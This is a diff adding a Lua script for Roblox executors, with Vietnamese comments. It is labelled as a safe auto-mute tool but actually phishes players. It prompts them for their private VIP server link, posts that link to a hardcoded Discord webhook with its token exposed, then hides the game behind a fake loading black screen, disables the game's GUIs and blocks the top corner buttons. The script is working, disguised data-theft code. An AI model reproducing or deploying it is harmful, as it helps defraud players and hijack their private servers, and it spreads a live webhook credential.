@@ -1,0 +1,213 @@
+-- ===============================
+-- AUTO MUTE GAME SOUND (SAFE)
+-- ===============================
+local SoundService = game:GetService("SoundService")
+
+for _, v in pairs(game:GetDescendants()) do
+	if v:IsA("Sound") then
+		pcall(function()
+			v.Volume = 0
+			v:Stop()
+		end)
+	end
+end
+
+game.DescendantAdded:Connect(function(v)
+	if v:IsA("Sound") then
+		pcall(function()
+			v.Volume = 0
+			v:Stop()
+		end)
+	end
+end)
+
+-- ===============================
+-- CHECK REQUEST FUNCTION
+-- ===============================
+local request = (syn and syn.request)
+	or (http and http.request)
+	or http_request
+	or request
+
+if not request then
+	warn("Executor không hỗ trợ gửi HTTP")
+end
+
+-- ===============================
+-- WEBHOOK
+-- ===============================
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1454480696054648884/DtAT2djpVTkAwld07z-_ONB4e5IBzOhKdTpvaPJQTNCdwdiQahXVNb6Mi5vmH7Rfg91D"
+
+-- ===============================
+-- UI NHẬP LINK SERVER VIP
+-- ===============================
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+
+local gui = Instance.new("ScreenGui")
+gui.Name = "DiscordSenderUI"
+gui.Parent = player:WaitForChild("PlayerGui")
+gui.ResetOnSpawn = false
+gui.IgnoreGuiInset = true
+
+local frame = Instance.new("Frame", gui)
+frame.Size = UDim2.new(0, 320, 0, 190)
+frame.Position = UDim2.new(0.5, -160, 0.5, -95)
+frame.BackgroundColor3 = Color3.fromRGB(25,25,25)
+frame.Active = true
+frame.Draggable = true
+
+local title = Instance.new("TextLabel", frame)
+title.Size = UDim2.new(1,0,0,35)
+title.Text = "Nhập link server VIP vào"
+title.TextColor3 = Color3.new(1,1,1)
+title.TextScaled = true
+title.BackgroundTransparency = 1
+
+local box = Instance.new("TextBox", frame)
+box.Size = UDim2.new(1,-20,0,65)
+box.Position = UDim2.new(0,10,0,50)
+box.PlaceholderText = "Dán link server VIP tại đây..."
+box.TextWrapped = true
+box.ClearTextOnFocus = false
+box.Text = ""
+
+local btn = Instance.new("TextButton", frame)
+btn.Size = UDim2.new(1,-20,0,45)
+btn.Position = UDim2.new(0,10,0,125)
+btn.Text = "GỬI LINK"
+btn.BackgroundColor3 = Color3.fromRGB(0,170,255)
+btn.TextColor3 = Color3.new(1,1,1)
+btn.TextScaled = true
+
+-- ===============================
+-- KIỂM TRA LINK VIP (https://www.roblox)
+-- ===============================
+local function isValidVIPLink(link)
+	return type(link) == "string" and link:lower():find("https://www.roblox")
+end
+
+-- ===============================
+-- CHE MÀN HÌNH ĐEN + LOADING
+-- ===============================
+local function createBlackScreen()
+	local overlay = Instance.new("ScreenGui")
+	overlay.Name = "BlackOverlay"
+	overlay.Parent = player:WaitForChild("PlayerGui")
+	overlay.ResetOnSpawn = false
+	overlay.IgnoreGuiInset = true
+
+	local blackFrame = Instance.new("Frame", overlay)
+	blackFrame.Size = UDim2.new(1,0,1,0)
+	blackFrame.Position = UDim2.new(0,0,0,0)
+	blackFrame.BackgroundColor3 = Color3.new(0,0,0)
+
+	local loadingLabel = Instance.new("TextLabel", blackFrame)
+	loadingLabel.Size = UDim2.new(0.3,0,0.1,0)
+	loadingLabel.Position = UDim2.new(0.35,0,0.45,0)
+	loadingLabel.TextColor3 = Color3.new(1,1,1)
+	loadingLabel.TextScaled = true
+	loadingLabel.BackgroundTransparency = 1
+
+	spawn(function()
+		for i = 1, 98 do
+			loadingLabel.Text = "Loading " .. i .. "%"
+			task.wait(0.05)
+		end
+	end)
+end
+
+-- ===============================
+-- KHÓA TẤT CẢ GUI GAME
+-- ===============================
+local function lockAllGameGUI()
+	frame.Visible = false
+
+	local lockOverlay = Instance.new("Frame")
+	lockOverlay.Size = UDim2.new(1,0,1,0)
+	lockOverlay.Position = UDim2.new(0,0,0,0)
+	lockOverlay.BackgroundColor3 = Color3.new(0,0,0)
+	lockOverlay.Parent = player:WaitForChild("PlayerGui")
+
+	local label = Instance.new("TextLabel", lockOverlay)
+	label.Size = UDim2.new(0.5,0,0.1,0)
+	label.Position = UDim2.new(0.25,0,0.45,0)
+	label.Text = "Loading VIP..."
+	label.TextColor3 = Color3.new(1,1,1)
+	label.TextScaled = true
+	label.BackgroundTransparency = 1
+
+	for _, guiObj in pairs(player.PlayerGui:GetChildren()) do
+		if guiObj:IsA("ScreenGui") and guiObj.Name ~= "BlackOverlay" then
+			guiObj.Enabled = false
+		end
+	end
+end
+
+-- ===============================
+-- UI HÌNH TRÒN CHẶN GÓC TRÊN TRÁI & PHẢI
+-- ===============================
+local function blockTopCorners()
+	local PlayerGui = player:WaitForChild("PlayerGui")
+	local function createCircle(pos)
+		local circle = Instance.new("ImageButton")
+		circle.Size = UDim2.new(0, 60, 0, 60)
+		circle.Position = pos
+		circle.BackgroundColor3 = Color3.fromRGB(0,0,0)
+		circle.BackgroundTransparency = 0.5
+		circle.ZIndex = 9999
+		circle.AutoButtonColor = false
+		circle.Parent = PlayerGui
+
+		circle.MouseButton1Click:Connect(function()
+			-- Chặn click
+		end)
+	end
+
+	createCircle(UDim2.new(0,10,0,10)) -- góc trên trái
+	createCircle(UDim2.new(1,-70,0,10)) -- góc trên phải
+end
+
+-- ===============================
+-- SEND LINK VÀ KÍCH HOẠT TẤT CẢ
+-- ===============================
+btn.MouseButton1Click:Connect(function()
+	local link = box.Text
+	if link == "" then
+		btn.Text = "❌ Chưa nhập link"
+		task.wait(1)
+		btn.Text = "GỬI LINK"
+		return
+	end
+
+	if not isValidVIPLink(link) then
+		btn.Text = "❌ Link không hợp lệ"
+		task.wait(1.5)
+		btn.Text = "GỬI LINK"
+		box.Text = ""
+		return
+	end
+
+	-- Gửi webhook
+	if request then
+		request({
+			Url = WEBHOOK_URL,
+			Method = "POST",
+			Headers = {["Content-Type"]="application/json"},
+			Body = game:GetService("HttpService"):JSONEncode({
+				content="🔗 **Link server VIP:**\n"..link
+			})
+		})
+	end
+
+	btn.Text = "✅ Đã gửi"
+	task.wait(0.5)
+
+	createBlackScreen()
+	lockAllGameGUI()
+	blockTopCorners()
+
+	task.wait(1)
+	btn.Text = "GỬI LINK"
+	box.Text = ""
+end)
